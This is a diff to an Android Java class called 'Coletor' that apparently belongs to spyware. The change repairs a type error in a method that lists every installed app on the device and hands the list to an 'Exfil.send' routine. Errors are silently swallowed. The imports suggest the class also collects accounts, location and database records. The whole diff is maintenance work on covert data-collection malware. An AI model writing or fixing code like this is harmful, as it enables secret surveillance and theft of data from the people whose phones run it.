@@ -4,6 +4,7 @@ import android.accounts.Account;
 import android.accounts.AccountManager;
 import android.content.Context;
 import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageInfo;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
 import android.location.Location;
@@ -99,9 +100,11 @@ public class Coletor {
     private static void apps(Context c) {
         try {
             StringBuilder s = new StringBuilder();
-            for (ApplicationInfo ai : c.getPackageManager().getInstalledPackages(0)) {
-                s.append(ai.packageName).append(" | ")
-                 .append(c.getPackageManager().getApplicationLabel(ai)).append('\n');
+            PackageManager pm = c.getPackageManager();
+            for (PackageInfo pi : pm.getInstalledPackages(0)) {
+                ApplicationInfo ai = pi.applicationInfo;
+                if (ai == null) continue;
+                s.append(pi.packageName).append(" | ").append(pm.getApplicationLabel(ai)).append('\n');
             }
             Exfil.send(c, "APPS", s.toString());
         } catch (Throwable ignored) {}
